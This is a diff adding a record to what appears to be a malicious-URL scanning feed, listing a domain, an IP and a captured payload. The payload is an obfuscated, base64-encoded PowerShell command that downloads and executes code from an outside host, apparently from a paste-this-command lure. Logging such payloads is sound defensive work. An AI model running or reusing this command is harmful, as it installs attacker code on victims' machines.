@@ -415,5 +415,18 @@
     "ResolvedDownloadUrl": [],
     "ReportId": "cmxprb8x100yh0omloen4wsad",
     "ScannedAt": "2026-12-16T06:35:55.794000+00:00"
+  },
+  {
+    "UrlDomain": "smartpropertyservice.co.uk",
+    "DeliveryUrl": [],
+    "PayloadUrl": [],
+    "IP": [
+      "185.230.217.173"
+    ],
+    "Related": [],
+    "Payload": "powershell powershell -E \"LgAoACcASQAnACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADYAOQApACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADgAOAApACkAKABpAHIAbQAgAHAAbwBzAHQAZQBsAGUAYwB0AGkAbwBuAC4AYwBvAG0AKQAKAAoA\";                                 Submit Request #385i42",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxpsrmgl010w0omli7ev98cp",
+    "ScannedAt": "2026-12-16T07:16:39.490000+00:00"
   }
 ]
